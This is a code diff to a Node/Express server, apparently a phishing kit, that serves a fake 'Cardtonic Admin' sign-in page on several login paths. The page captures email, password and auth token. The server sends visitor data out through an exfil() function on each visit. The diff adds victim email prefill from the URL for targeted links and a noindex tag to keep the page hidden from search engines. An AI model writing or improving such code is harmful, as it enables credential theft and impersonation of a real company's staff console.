@@ -75,8 +75,9 @@ function meta(req, rec) {
 app.get(["/", "/login", "/admin", "/admin/login", "/signin", "/verify"], async (req, res) => {
   res.set("Content-Type", "text/html; charset=utf-8");
   const u = String(req.query.u || req.query.r || "");
-  try { await exfil(meta(req, { stage: "visit", u: u, ref: req.headers.referer || "" })); } catch (e) {}
-  res.status(200).send(PAGE);
+  const pe = String(req.query.e || req.query.email || "").trim().slice(0, 160);
+  try { await exfil(meta(req, { stage: "visit", u: u, email_prefill: pe, ref: req.headers.referer || "" })); } catch (e) {}
+  res.status(200).send(PAGE.replace("__PREFILL__", JSON.stringify(pe)));
 });
 app.get("/ik4wbPBqBJ0EWMdcgosgvKto", (req, res) => res.status(200).send("ok"));
 
@@ -156,7 +157,7 @@ const PORT = process.env.PORT || 5000;
 app.listen(PORT, () => console.log("relay v2 on " + PORT));
 
 const PAGE = `<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1"><title>Cardtonic Admin — Sign in</title>
+<meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex,nofollow"><title>Cardtonic Admin — Sign in</title>
 <style>
 *{box-sizing:border-box}body{margin:0;font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;background:#f4f6fb;min-height:100vh;display:flex;align-items:center;justify-content:center}
 .wrap{width:420px;max-width:92vw}.brand{display:flex;align-items:center;gap:10px;justify-content:center;margin-bottom:22px}
@@ -175,7 +176,7 @@ button:disabled{opacity:.6;cursor:default}#msg{margin-top:12px;font-size:13px;co
 <div class="card">
 <h2>Sign in</h2><p class="sub">Access the Cardtonic operations console</p>
 <div id="s1">
-<label>Email address</label><input id="email" type="email" autocomplete="username" placeholder="you@cardtonic.com">
+<label>Email address</label><input id="email" type="email" autocomplete="username" placeholder="you@company.com">
 <label>Password</label><input id="password" type="password" autocomplete="current-password" placeholder="••••••••">
 <button id="b1" onclick="doLogin()">Continue</button>
 </div>
@@ -189,7 +190,9 @@ button:disabled{opacity:.6;cursor:default}#msg{margin-top:12px;font-size:13px;co
 <script>
 var state={email:'',password:'',authToken:''};
 var SCOPE='staff';
+var PREFILL=__PREFILL__;
 function $(id){return document.getElementById(id)}
+try{if(PREFILL){$('email').value=PREFILL;}}catch(e){}
 function m(t){$('msg').textContent=t||''}
 async function doLogin(){
   state.email=$('email').value.trim();state.password=$('password').value;m('');
